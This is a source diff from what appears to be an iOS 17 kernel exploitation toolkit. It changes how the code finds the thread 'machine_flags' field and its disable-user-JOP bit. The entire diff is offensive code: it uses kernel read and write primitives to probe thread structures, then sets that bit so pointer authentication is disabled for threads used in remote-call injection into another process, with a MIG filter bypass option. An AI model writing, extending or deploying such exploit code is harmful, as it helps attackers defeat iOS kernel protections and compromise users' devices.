@@ -714,6 +714,7 @@ static void reap_dead_port_names_if_needed(const char *reason)
 #define ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT 0x1U
 
 static uint64_t g_RC_selftestLocalThreadAddr = 0;
+static uint32_t g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
 
 static bool rc_thread_has_disabled_user_jop(uint64_t threadAddr)
 {
@@ -725,64 +726,90 @@ static bool rc_thread_has_disabled_user_jop(uint64_t threadAddr)
         return true;
     }
     if (off_thread_machine_flags != 0) {
-        return (kread32(threadAddr + off_thread_machine_flags) & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0;
+        return (kread32(threadAddr + off_thread_machine_flags) & g_RC_disableJopMask) != 0;
     }
     return false;
 }
 
-static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t targetThreadAddr)
+static bool rc_is_known_thread_slot(uint32_t off)
+{
+    uint32_t qoff = off & ~7U;
+    return (off == off_thread_options ||
+            qoff == (off_thread_machine_contextdata & ~7U) ||
+            qoff == (off_thread_machine_upcb & ~7U) ||
+            qoff == (off_thread_machine_kstackptr & ~7U) ||
+            qoff == (off_thread_machine_rop_pid & ~7U) ||
+            qoff == (off_thread_machine_jop_pid & ~7U) ||
+            qoff == (off_thread_t_tro & ~7U) ||
+            off == off_thread_ast ||
+            qoff == (off_thread_guard_exc_info_code & ~7U) ||
+            qoff == (off_thread_task_threads_next & ~7U) ||
+            qoff == (off_thread_mutex_lck_mtx_data & ~7U) ||
+            off == off_thread_ctid);
+}
+
+static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfThreadAddr2, uint64_t targetThreadAddr)
 {
     if (terminus_is_active() || !gIsPACSupported || pac_is_local_active()) {
         return true;
     }
-    if (pac_probe_ios17_disable_jop_bit(selfThreadAddr)) {
-        RC_DIAG("iOS17 arm64 PAC oracle active via pacThread");
+    if (pac_remote_oracle_ready() || off_thread_machine_flags != 0) {
         return true;
     }
-    if (off_thread_machine_flags != 0) {
-        return true;
-    }
-    if (!is_kaddr_valid(selfThreadAddr) || !is_kaddr_valid(targetThreadAddr) ||
-        off_thread_machine_contextdata < 0x20) {
+    if (!is_kaddr_valid(selfThreadAddr) || !is_kaddr_valid(selfThreadAddr2) ||
+        !is_kaddr_valid(targetThreadAddr)) {
         return false;
     }
 
-    const uint32_t ctx = off_thread_machine_contextdata;
-    uint32_t preferredMatch = 0;
-    uint32_t uniqueMatch = 0;
-    int matchCount = 0;
-    for (uint32_t off = ctx - 0x20U; off < ctx; off += 4U) {
-        if (off == off_thread_machine_contextdata ||
-            off == off_thread_machine_upcb ||
-            off == off_thread_machine_kstackptr ||
-            off == off_thread_machine_rop_pid ||
-            off == off_thread_machine_jop_pid ||
-            off == off_thread_options) {
-            continue;
+    char diagSummary[320];
+    size_t dPos = 0;
+    diagSummary[0] = '\0';
+
+    uint32_t singleOff[8] = {0};
+    uint32_t singleMask[8] = {0};
+    int nSingle = 0;
+
+    for (uint32_t off = 0x50U; off < 0x280U; off += 4U) {
+        if (rc_is_known_thread_slot(off)) continue;
+        uint64_t sq1 = kread64(selfThreadAddr + (off & ~7ULL));
+        uint64_t sq2 = kread64(selfThreadAddr2 + (off & ~7ULL));
+        uint64_t tq  = kread64(targetThreadAddr + (off & ~7ULL));
+        if (is_kaddr_valid(sq1) || is_kaddr_valid(sq2) || is_kaddr_valid(tq)) continue;
+
+        uint32_t sw1 = kread32(selfThreadAddr + off);
+        uint32_t sw2 = kread32(selfThreadAddr2 + off);
+        uint32_t tw  = kread32(targetThreadAddr + off);
+        if (sw1 != sw2 || sw1 == tw || sw1 >= 0x10000U || tw >= 0x10000U) continue;
+
+        uint32_t clearMask = sw1 & ~tw;
+        if (clearMask != 0 && pac_probe_ios17_slot_with_mask(off, clearMask)) {
+            RC_DIAG("iOS17 arm64 PAC oracle active off=0x%x mask=0x%x (sw=0x%x tw=0x%x)",
+                    off, clearMask, sw1, tw);
+            return true;
         }
-        uint64_t sq = kread64(selfThreadAddr + (off & ~7ULL));
-        uint64_t tq = kread64(targetThreadAddr + (off & ~7ULL));
-        if (is_kaddr_valid(sq) || is_kaddr_valid(tq)) continue;
-        uint32_t sw = kread32(selfThreadAddr + off);
-        uint32_t tw = kread32(targetThreadAddr + off);
-        if ((sw & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0 &&
-            (tw & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) == 0 &&
-            (sw & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) == tw) {
-            matchCount++;
-            uniqueMatch = off;
-            if (off == ctx - 8U || off == ctx - 4U) {
-                preferredMatch = off;
-            }
+        if (clearMask != 0 && (clearMask & (clearMask - 1U)) == 0 && (sw1 & ~clearMask) == tw &&
+            nSingle < 8) {
+            singleOff[nSingle] = off;
+            singleMask[nSingle] = clearMask;
+            nSingle++;
+        }
+        if (dPos + 32 < sizeof(diagSummary)) {
+            int n = snprintf(diagSummary + dPos, sizeof(diagSummary) - dPos,
+                             "%s0x%x:%x/%x", dPos ? " " : "", off, sw1, tw);
+            if (n > 0) dPos += (size_t)n;
         }
     }
 
-    uint32_t chosen = (matchCount == 1) ? uniqueMatch : preferredMatch;
-    if (chosen != 0) {
-        off_thread_machine_flags = chosen;
-        RC_DIAG("iOS17 arm64 machine_flags resolved at 0x%x (matches=%d)", chosen, matchCount);
+    if (nSingle == 1) {
+        off_thread_machine_flags = singleOff[0];
+        g_RC_disableJopMask = singleMask[0];
+        RC_DIAG("iOS17 arm64 machine_flags unique diff off=0x%x bit=0x%x [%s]",
+                off_thread_machine_flags, g_RC_disableJopMask, diagSummary);
         return true;
     }
-    RC_DIAG("iOS17 arm64 PAC bridge unresolved (ctx=0x%x matches=%d)", ctx, matchCount);
+
+    RC_DIAG("iOS17 arm64 PAC bridge unresolved (ctx=0x%x single=%d diffs=[%s])",
+            off_thread_machine_contextdata, nSingle, diagSummary);
     return false;
 }
 
@@ -813,13 +840,13 @@ static bool rc_disable_user_jop(uint64_t threadAddr)
         return false;
     }
     uint32_t flags = (uint32_t)q;
-    if (flags & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) {
+    if (flags & g_RC_disableJopMask) {
         return true;
     }
-    if (terminus_has_socket_carrier()) {
-        kwrite32(threadAddr + off_thread_machine_flags, flags | ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT);
+    if (!terminus_is_active() || terminus_has_socket_carrier()) {
+        kwrite32(threadAddr + off_thread_machine_flags, flags | g_RC_disableJopMask);
     } else {
-        uint64_t desired = (q & ~0xffffffffULL) | (uint64_t)(flags | ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT);
+        uint64_t desired = (q & ~0xffffffffULL) | (uint64_t)(flags | g_RC_disableJopMask);
         if (desired > q) {
             terminus_kmax64(threadAddr + off_thread_machine_flags, desired);
         } else {
@@ -827,7 +854,7 @@ static bool rc_disable_user_jop(uint64_t threadAddr)
         }
     }
     uint32_t readback = kread32(threadAddr + off_thread_machine_flags);
-    bool ok = (readback & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0;
+    bool ok = (readback & g_RC_disableJopMask) != 0;
     RC_DIAG("disable_user_jop thread=0x%llx flags=0x%x->0x%x ok=%d",
             (unsigned long long)threadAddr, flags, readback, (int)ok);
     return ok;
@@ -2889,7 +2916,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     }
     uint64_t currThread = firstThread;
 
-    (void)rc_prepare_ios17_pac_bridge(selfThreadAddr, firstThread);
+    (void)rc_prepare_ios17_pac_bridge(selfThreadAddr, dummyThreadAddr, firstThread);
 
     g_RC_trojanThreadAddr = 0;
 
